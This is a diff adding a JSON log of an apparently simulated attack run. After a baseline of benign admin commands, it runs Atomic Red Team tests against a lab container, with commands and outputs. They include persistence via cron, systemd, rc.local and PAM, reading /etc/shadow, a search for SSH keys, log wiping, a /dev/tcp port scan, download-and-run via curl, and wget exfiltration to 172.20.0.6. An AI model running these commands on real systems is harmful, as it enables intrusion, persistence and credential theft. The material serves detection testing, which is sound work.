@@ -1,0 +1,488 @@
+{
+ "attacker_ip": "172.20.0.6",
+ "victim": "victim",
+ "gap_s": 45.0,
+ "art_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+ "baseline": {
+  "start": 1797617858.7202222,
+  "commands": [
+   {
+    "cmd": "apt-get -o Debug::NoLocking=1 --simulate install nginx >/dev/null",
+    "t0": 1797617858.7202237,
+    "t1": 1797617858.8868017,
+    "rc": 100,
+    "out_tail": "E: Unable to locate package nginx\n"
+   },
+   {
+    "cmd": "ls -la /srv /opt /var/log >/dev/null",
+    "t0": 1797617866.90289,
+    "t1": 1797617867.0923088,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "df -h; free -m; uptime",
+    "t0": 1797617875.1023052,
+    "t1": 1797617875.2873669,
+    "rc": 0,
+    "out_tail": "G   72G  85% /pki\n/dev/vda1               453G  135G  295G  32% /etc/hosts\ntmpfs                   4.0K     0  4.0K   0% /proc/scsi\n               total        used        free      shared  buff/cache   available\nMem:            4900        3369         118         184        1903        1531\nSwap:           1023         700         323\n 18:17:55 up 11:26,  0 user,  load average: 0.76, 0.63, 0.63\n"
+   },
+   {
+    "cmd": "ps aux >/dev/null",
+    "t0": 1797617883.288867,
+    "t1": 1797617883.4823945,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "tail -n 20 /var/log/dpkg.log >/dev/null 2>&1 || true",
+    "t0": 1797617891.4840245,
+    "t1": 1797617891.654981,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "mkdir -p /srv/app && echo \"workers=4\" > /srv/app/app.conf",
+    "t0": 1797617899.656756,
+    "t1": 1797617899.860592,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "tar czf /srv/backup.tgz /srv/app",
+    "t0": 1797617907.8609748,
+    "t1": 1797617908.0448313,
+    "rc": 0,
+    "out_tail": "tar: Removing leading `/' from member names\n"
+   },
+   {
+    "cmd": "python3 -c \"import json; print(json.dumps({'ok': True}))\"",
+    "t0": 1797617916.0482826,
+    "t1": 1797617916.244292,
+    "rc": 0,
+    "out_tail": "{\"ok\": true}\n"
+   },
+   {
+    "cmd": "curl -s -o /dev/null http://{attacker_ip}:8000/health || true",
+    "t0": 1797617924.2509623,
+    "t1": 1797617924.4580579,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "crontab -l >/dev/null 2>&1 || true",
+    "t0": 1797617932.4581783,
+    "t1": 1797617932.6233387,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "grep -c processor /proc/cpuinfo",
+    "t0": 1797617940.6325943,
+    "t1": 1797617940.8349862,
+    "rc": 0,
+    "out_tail": "8\n"
+   },
+   {
+    "cmd": "id; hostname; date",
+    "t0": 1797617948.8404922,
+    "t1": 1797617949.0352457,
+    "rc": 0,
+    "out_tail": "uid=0(root) gid=0(root) groups=0(root)\nsim-victim\nFri Dec 18 18:19:09 UTC 2026\n"
+   },
+   {
+    "cmd": "systemctl --version >/dev/null 2>&1 || true",
+    "t0": 1797617957.0468214,
+    "t1": 1797617957.2427807,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "echo \"nameserver 10.0.0.53\" | tee /srv/app/resolv.example >/dev/null",
+    "t0": 1797617965.2530327,
+    "t1": 1797617965.4481945,
+    "rc": 0,
+    "out_tail": ""
+   },
+   {
+    "cmd": "find /srv -name '*.conf' -type f",
+    "t0": 1797617973.449288,
+    "t1": 1797617973.6218185,
+    "rc": 0,
+    "out_tail": "/srv/app/app.conf\n"
+   },
+   {
+    "cmd": "sha256sum /srv/backup.tgz",
+    "t0": 1797617981.6322718,
+    "t1": 1797617981.8292813,
+    "rc": 0,
+    "out_tail": "b9f955370e405c4e9d4bf3dfc9f3a04b221a9169daee0a0614b17b4a51d921c0  /srv/backup.tgz\n"
+   }
+  ],
+  "end": 1797617989.8280454
+ },
+ "tests": [
+  {
+   "technique": "T1059.004",
+   "tactic": "execution",
+   "guid": "ee72b37d-b8f5-46a5-a9e7-0ff50035ffd5",
+   "name": "Shell Creation using awk command",
+   "shell": "sh",
+   "command": "awk 'BEGIN {system(\"/bin/sh &\")}'",
+   "t0": 1797618049.8638372,
+   "t1": 1797618050.054516,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1140",
+   "tactic": "defense-evasion",
+   "guid": "b4f6a567-a27a-41e5-b8ef-ac4b4008bb7e",
+   "name": "Base64 decoding with shell utilities",
+   "shell": "sh",
+   "command": "ENCODED=$(echo 'Hello from Atomic Red Team test T1140!' | base64)\nprintf $ENCODED | base64 -d\necho $ENCODED | base64 -d\necho $(echo $ENCODED) | base64 -d\necho $ENCODED > /tmp/T1140.encoded && base64 -d /tmp/T1140.encoded\necho $ENCODED > /tmp/T1140.encoded && base64 -d < /tmp/T1140.encoded\necho $ENCODED > /tmp/T1140.encoded && cat /tmp/T1140.encoded | base64 -d\necho $ENCODED > /tmp/T1140.encoded && cat < /tmp/T1140.encoded | base64 -d\nbash -c \"{echo,\\\"$(echo $ENCODED)\\\"}|{base64,-d}\"\n",
+   "t0": 1797618094.9012501,
+   "t1": 1797618095.092041,
+   "rc": 0,
+   "out_tail": "Hello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\nHello from Atomic Red Team test T1140!\n"
+  },
+  {
+   "technique": "T1053.003",
+   "tactic": "persistence",
+   "guid": "078e69eb-d9fb-450e-b9d0-2e118217c846",
+   "name": "Cron - Add script to /etc/cron.d folder",
+   "shell": "sh",
+   "command": "echo \"echo '*/5     *       *       *       *       root    echo \"Hello from Atomic Red Team\"' > /tmp/atomic.log\" > /etc/cron.d/persistevil\n",
+   "t0": 1797618139.9207892,
+   "t1": 1797618140.106101,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1543.002",
+   "tactic": "persistence",
+   "guid": "d9e4f24f-aa67-4c6e-bcbf-85622b697a7c",
+   "name": "Create Systemd Service",
+   "shell": "bash",
+   "command": "echo \"[Unit]\" > /etc/systemd/system/art-systemd-service.service\necho \"Description=Atomic Red Team Systemd Service\" >> /etc/systemd/system/art-systemd-service.service\necho \"\" >> /etc/systemd/system/art-systemd-service.service\necho \"[Service]\" >> /etc/systemd/system/art-systemd-service.service\necho \"Type=simple\"\necho \"ExecStart=/bin/touch /tmp/art-systemd-execstart-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStartPre=/bin/touch /tmp/art-systemd-execstartpre-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStartPost=/bin/touch /tmp/art-systemd-execstartpost-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecReload=/bin/touch /tmp/art-systemd-execreload-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStop=/bin/touch /tmp/art-systemd-execstop-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"ExecStopPost=/bin/touch /tmp/art-systemd-execstoppost-marker\" >> /etc/systemd/system/art-systemd-service.service\necho \"\" >> /etc/systemd/system/art-systemd-service.service\necho \"[Install]\" >> /etc/systemd/system/art-systemd-service.service\necho \"WantedBy=default.target\" >> /etc/systemd/system/art-systemd-service.service\nsystemctl daemon-reload\nsystemctl enable art-systemd-service.service\nsystemctl start art-systemd-service.service\n",
+   "t0": 1797618184.951426,
+   "t1": 1797618185.1466312,
+   "rc": 127,
+   "out_tail": "Type=simple\nbash: line 15: systemctl: command not found\nbash: line 16: systemctl: command not found\nbash: line 17: systemctl: command not found\n"
+  },
+  {
+   "technique": "T1098.004",
+   "tactic": "persistence",
+   "guid": "342cc723-127c-4d3a-8292-9c0c6b4ecadc",
+   "name": "Modify SSH Authorized Keys",
+   "shell": "sh",
+   "command": "if [ -f ~/.ssh/authorized_keys ]; then ssh_authorized_keys=$(cat ~/.ssh/authorized_keys); echo \"$ssh_authorized_keys\" > ~/.ssh/authorized_keys; fi;\n",
+   "t0": 1797618229.965818,
+   "t1": 1797618230.1652856,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1546.004",
+   "tactic": "persistence",
+   "guid": "0a898315-4cfa-4007-bafe-33a4646d115f",
+   "name": "Add command to .bashrc",
+   "shell": "sh",
+   "command": "echo 'echo \"Hello from Atomic Red Team T1546.004\" > /tmp/T1546.004' >> ~/.bashrc\n",
+   "t0": 1797618274.9939315,
+   "t1": 1797618275.1784112,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1136.001",
+   "tactic": "persistence",
+   "guid": "40d8eabd-e394-46f6-8785-b9bfa1d011d2",
+   "name": "Create a user account on a Linux system",
+   "shell": "bash",
+   "command": "useradd -M -N -r -s /bin/bash -c evil_account evil_user\n",
+   "t0": 1797618320.034201,
+   "t1": 1797618320.2329,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1037.004",
+   "tactic": "persistence",
+   "guid": "126f71af-e1c9-405c-94ef-26a47b16c102",
+   "name": "rc.local",
+   "shell": "sh",
+   "command": "filename='/etc/rc.local';if [ ! -f $filename ];then sudo touch $filename;else sudo cp $filename /etc/rc.local.original;fi\n[ \"$(uname)\" = 'FreeBSD' ] && alias python3=python3.9 && printf '#\\!/usr/local/bin/bash' | sudo tee /etc/rc.local || printf '#!/bin/bash' | sudo tee /etc/rc.local\necho \"\\npython3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMubG9jYWwgPiAvdG1wL1QxMDM3LjAwNC5yYy5sb2NhbCcpCgo='))\\\"\" | sudo tee -a /etc/rc.local\nprintf 'exit 0' | sudo tee -a /etc/rc.local\nsudo chmod +x /etc/rc.local\n",
+   "t0": 1797618365.0474298,
+   "t1": 1797618365.2550282,
+   "rc": 0,
+   "out_tail": "#!/bin/bash\npython3 -c \"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgcmMubG9jYWwgPiAvdG1wL1QxMDM3LjAwNC5yYy5sb2NhbCcpCgo='))\"\nexit 0"
+  },
+  {
+   "technique": "T1548.001",
+   "tactic": "privilege-escalation",
+   "guid": "759055b3-3885-4582-a8ec-c00c9d64dd79",
+   "name": "Set a SetUID flag on file",
+   "shell": "sh",
+   "command": "sudo touch /tmp/evilBinary\nsudo chown root /tmp/evilBinary\nsudo chmod u+xs /tmp/evilBinary\n",
+   "t0": 1797618410.070012,
+   "t1": 1797618410.2739043,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1548.003",
+   "tactic": "privilege-escalation",
+   "guid": "91a60b03-fb75-4d24-a42e-2eb8956e8de1",
+   "name": "Disable tty_tickets for sudo caching",
+   "shell": "sh",
+   "command": "sudo sh -c \"echo Defaults \"'!'\"tty_tickets >> /etc/sudoers\"\nsudo visudo -c -f /etc/sudoers\n",
+   "t0": 1797618455.084566,
+   "t1": 1797618455.2714777,
+   "rc": 0,
+   "out_tail": "/etc/sudoers: parsed OK\n/etc/sudoers.d/README: parsed OK\n"
+  },
+  {
+   "technique": "T1556.003",
+   "tactic": "credential-access",
+   "guid": "4b9dde80-ae22-44b1-a82a-644bf009eb9c",
+   "name": "Malicious PAM rule",
+   "shell": "sh",
+   "command": "sudo sed -i \"1s,^,auth sufficient pam_succeed_if.so uid >= 0\\n,g\" /etc/pam.d/su-l\n",
+   "t0": 1797618500.0938613,
+   "t1": 1797618500.2782893,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1070.003",
+   "tactic": "defense-evasion",
+   "guid": "a934276e-2be5-4a36-93fd-98adbb5bd4fc",
+   "name": "Clear Bash history (rm)",
+   "shell": "sh",
+   "command": "rm ~/.bash_history\n",
+   "t0": 1797618545.1027083,
+   "t1": 1797618545.2762024,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1685.006",
+   "tactic": "defense-evasion",
+   "guid": "bd8ccc45-d632-481e-b7cf-c467627d68f9",
+   "name": "rm -rf",
+   "shell": "sh",
+   "command": "rm -rf /var/log/messages\nrm -rf /var/log/security\n",
+   "t0": 1797618590.1237342,
+   "t1": 1797618590.295043,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1564.001",
+   "tactic": "defense-evasion",
+   "guid": "61a782e5-9a19-40b5-8ba4-69a4b9f3d7be",
+   "name": "Create a hidden file in a hidden directory",
+   "shell": "sh",
+   "command": "mkdir /var/tmp/.hidden-directory\necho \"T1564.001\" > /var/tmp/.hidden-directory/.hidden-file\n",
+   "t0": 1797618635.136104,
+   "t1": 1797618635.309853,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1036.005",
+   "tactic": "defense-evasion",
+   "guid": "812c3ab8-94b0-4698-a9bf-9420af23ce24",
+   "name": "Execute a process from a directory masquerading as the current parent directory",
+   "shell": "sh",
+   "command": "mkdir $HOME/...\ncp $(which sh) $HOME/...\n$HOME/.../sh -c \"echo Hello from the Atomic Red Team test T1036.005#1\"\n",
+   "t0": 1797618680.1458225,
+   "t1": 1797618680.3204834,
+   "rc": 0,
+   "out_tail": "Hello from the Atomic Red Team test T1036.005#1\n"
+  },
+  {
+   "technique": "T1222.002",
+   "tactic": "defense-evasion",
+   "guid": "e7469fe2-ad41-4382-8965-99b94dd3c13f",
+   "name": "chattr - Remove immutable file attribute",
+   "shell": "sh",
+   "command": "chattr -i /var/spool/cron/root\n",
+   "t0": 1797618725.1616411,
+   "t1": 1797618725.3357172,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1070.006",
+   "tactic": "defense-evasion",
+   "guid": "631ea661-d661-44b0-abdb-7a7f3fc08e50",
+   "name": "Modify file timestamps using reference file",
+   "shell": "sh",
+   "command": "touch /tmp/T1070.006-reference.txt\ntouch -acmr /bin/sh /tmp/T1070.006-reference.txt\n",
+   "t0": 1797618770.1872194,
+   "t1": 1797618770.3702374,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1003.008",
+   "tactic": "credential-access",
+   "guid": "3723ab77-c546-403c-8fb4-bb577033b235",
+   "name": "Access /etc/shadow (Local)",
+   "shell": "bash",
+   "command": "sudo cat /etc/shadow > /tmp/T1003.008.txt\ncat /tmp/T1003.008.txt\n",
+   "t0": 1797618815.2012851,
+   "t1": 1797618815.3860524,
+   "rc": 0,
+   "out_tail": "0:99999:7:::\ngames:*:20780:0:99999:7:::\nman:*:20780:0:99999:7:::\nlp:*:20780:0:99999:7:::\nmail:*:20780:0:99999:7:::\nnews:*:20780:0:99999:7:::\nuucp:*:20780:0:99999:7:::\nproxy:*:20780:0:99999:7:::\nwww-data:*:20780:0:99999:7:::\nbackup:*:20780:0:99999:7:::\nlist:*:20780:0:99999:7:::\nirc:*:20780:0:99999:7:::\n_apt:*:20780:0:99999:7:::\nnobody:*:20780:0:99999:7:::\nsshd:!:20805::::::\nevil_user:!:20805::::::\n"
+  },
+  {
+   "technique": "T1552.004",
+   "tactic": "credential-access",
+   "guid": "46959285-906d-40fa-9437-5a439accd878",
+   "name": "Discover Private SSH Keys",
+   "shell": "sh",
+   "command": "find / -name \"id_rsa\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null\nexit 0\n",
+   "t0": 1797618860.227567,
+   "t1": 1797618860.488736,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1552.003",
+   "tactic": "credential-access",
+   "guid": "3cfde62b-7c33-4b26-a61e-755d6131c8ce",
+   "name": "Search Through Bash History",
+   "shell": "sh",
+   "command": "cat ~/.bash_history | grep -e '-p ' -e 'pass' -e 'ssh' > /tmp/loot.txt\n",
+   "t0": 1797618905.2339597,
+   "t1": 1797618905.4063904,
+   "rc": 1,
+   "out_tail": "cat: /root/.bash_history: No such file or directory\n"
+  },
+  {
+   "technique": "T1087.001",
+   "tactic": "discovery",
+   "guid": "f8aab3dd-5990-4bf8-b8ab-2226c951696f",
+   "name": "Enumerate all accounts (Local)",
+   "shell": "sh",
+   "command": "cat /etc/passwd > /tmp/T1087.001.txt\ncat /tmp/T1087.001.txt\n",
+   "t0": 1797618950.2652528,
+   "t1": 1797618950.4502883,
+   "rc": 0,
+   "out_tail": ":/var/www:/usr/sbin/nologin\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\n_apt:x:42:65534::/nonexistent:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nsshd:x:100:65534::/run/sshd:/usr/sbin/nologin\nevil_user:x:999:100:evil_account:/home/evil_user:/bin/bash\n"
+  },
+  {
+   "technique": "T1082",
+   "tactic": "discovery",
+   "guid": "cccb070c-df86-4216-a5bc-9fb60c74e27c",
+   "name": "List OS Information",
+   "shell": "sh",
+   "command": "uname -a >> \"/tmp/T1082.txt\"\nif [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/issue ]; then cat /etc/issue >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/os-release ]; then cat /etc/os-release >> \"/tmp/T1082.txt\"; fi\nuptime >> \"/tmp/T1082.txt\"\ncat \"/tmp/T1082.txt\" 2>/dev/null\n",
+   "t0": 1797618995.2953403,
+   "t1": 1797618995.476715,
+   "rc": 0,
+   "out_tail": "e Nov 10 17:08:40 UTC 2026 aarch64 GNU/Linux\nDebian GNU/Linux 12 \\n \\l\n\nPRETTY_NAME=\"Debian GNU/Linux 12 (bookworm)\"\nNAME=\"Debian GNU/Linux\"\nVERSION_ID=\"12\"\nVERSION=\"12 (bookworm)\"\nVERSION_CODENAME=bookworm\nID=debian\nHOME_URL=\"https://www.debian.org/\"\nSUPPORT_URL=\"https://www.debian.org/support\"\nBUG_REPORT_URL=\"https://bugs.debian.org/\"\n 18:36:35 up 11:45,  0 user,  load average: 0.42, 0.57, 0.63\n"
+  },
+  {
+   "technique": "T1033",
+   "tactic": "discovery",
+   "guid": "2a9b677d-a230-44f4-ad86-782df1ef108c",
+   "name": "System Owner/User Discovery",
+   "shell": "sh",
+   "command": "users\nw\nwho\n",
+   "t0": 1797619040.3133564,
+   "t1": 1797619040.5119326,
+   "rc": 0,
+   "out_tail": " 18:37:20 up 11:46,  0 user,  load average: 0.32, 0.52, 0.61\nUSER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\n"
+  },
+  {
+   "technique": "T1046",
+   "tactic": "discovery",
+   "guid": "68e907da-2539-48f6-9fc9-257a78c05540",
+   "inputs": {
+    "host": "{attacker_ip}"
+   },
+   "name": "Port Scan",
+   "shell": "bash",
+   "command": "for port in {1..65535}; do (2>/dev/null echo >/dev/tcp/172.20.0.6/$port) && echo port $port is open ; done\n",
+   "t0": 1797619085.3267648,
+   "t1": 1797619321.1061878,
+   "rc": 1,
+   "out_tail": "port 8000 is open\n"
+  },
+  {
+   "technique": "T1105",
+   "tactic": "command-and-control",
+   "guid": "bdc373c5-e9cf-4563-8a7b-a9ba720a90f3",
+   "inputs": {
+    "remote_url": "http://{attacker_ip}:8000/atomic.sh"
+   },
+   "name": "Linux Download File and Run",
+   "shell": "sh",
+   "command": "curl -sO http://172.20.0.6:8000/atomic.sh; chmod +x atomic.sh | bash atomic.sh\n",
+   "t0": 1797619321.138997,
+   "t1": 1797619321.330824,
+   "rc": 0,
+   "out_tail": "Hello From Atomic Red Team\n"
+  },
+  {
+   "technique": "T1071.001",
+   "tactic": "command-and-control",
+   "guid": "2d7c471a-e887-4b78-b0dc-b0df1f2e0658",
+   "inputs": {
+    "domain": "http://{attacker_ip}:8000/"
+   },
+   "name": "Malicious User Agents - Nix",
+   "shell": "sh",
+   "command": "curl -s -A \"HttpBrowser/1.0\" -m3 http://172.20.0.6:8000/\ncurl -s -A \"Wget/1.9+cvs-stable (Red Hat modified)\" -m3 http://172.20.0.6:8000/\ncurl -s -A \"Opera/8.81 (Windows NT 6.0; U; en)\" -m3 http://172.20.0.6:8000/\ncurl -s -A \"*<|>*\" -m3 http://172.20.0.6:8000/\n",
+   "t0": 1797619366.1552453,
+   "t1": 1797619366.3697083,
+   "rc": 0,
+   "out_tail": "\">\n<title>Directory listing for /</title>\n</head>\n<body>\n<h1>Directory listing for /</h1>\n<hr>\n<ul>\n<li><a href=\"atomic.sh\">atomic.sh</a></li>\n</ul>\n<hr>\n</body>\n</html>\n<!DOCTYPE HTML>\n<html lang=\"en\">\n<head>\n<meta charset=\"utf-8\">\n<title>Directory listing for /</title>\n</head>\n<body>\n<h1>Directory listing for /</h1>\n<hr>\n<ul>\n<li><a href=\"atomic.sh\">atomic.sh</a></li>\n</ul>\n<hr>\n</body>\n</html>\n"
+  },
+  {
+   "technique": "T1560.001",
+   "tactic": "collection",
+   "guid": "cde3c2af-3485-49eb-9c1f-0ed60e9cc0af",
+   "name": "Data Compressed - nix - gzip Single File",
+   "shell": "sh",
+   "command": "test -e $HOME/victim-gzip.txt && gzip -k $HOME/victim-gzip.txt || (echo 'confidential! SSN: 078-05-1120 - CCN: 4000 1234 5678 9101' >> $HOME/victim-gzip.txt; gzip -k $HOME/victim-gzip.txt)\n",
+   "t0": 1797619411.1915498,
+   "t1": 1797619411.3804612,
+   "rc": 0,
+   "out_tail": ""
+  },
+  {
+   "technique": "T1048.002",
+   "tactic": "exfiltration",
+   "guid": "7ccdfcfa-6707-46bc-b812-007ab6ff951c",
+   "inputs": {
+    "input_file": "/etc/os-release",
+    "endpoint_domain": "http://{attacker_ip}:8000/"
+   },
+   "name": "Exfiltrate data in a file over HTTPS using wget",
+   "shell": "sh",
+   "command": "wget --post-file=\"/etc/os-release\" --timeout=5 --no-check-certificate http://172.20.0.6:8000/ --delete-after\n",
+   "t0": 1797619456.2113173,
+   "t1": 1797619456.4034297,
+   "rc": 0,
+   "out_tail": "--2026-12-18 18:44:16--  http://172.20.0.6:8000/\nConnecting to 172.20.0.6:8000... connected.\nHTTP request sent, awaiting response... 200 OK\nLength: unspecified\nSaving to: \u2018index.html.tmp\u2019\n\n     0K                                                         990K=0s\n\n2026-12-18 18:44:16 (990 KB/s) - \u2018index.html.tmp\u2019 saved [3]\n\nRemoving index.html.tmp.\n"
+  },
+  {
+   "technique": "T1489",
+   "tactic": "impact",
+   "guid": "08b4718f-a8bf-4bb5-a552-294fc5178fea",
+   "name": "Linux - Stop service by killing process using pkill",
+   "shell": "sh",
+   "command": "sudo pkill -SIGTERM ^cron$\n",
+   "t0": 1797619501.229758,
+   "t1": 1797619501.4296772,
+   "rc": 0,
+   "out_tail": ""
+  }
+ ],
+ "end": 1797619666.2392948
+}
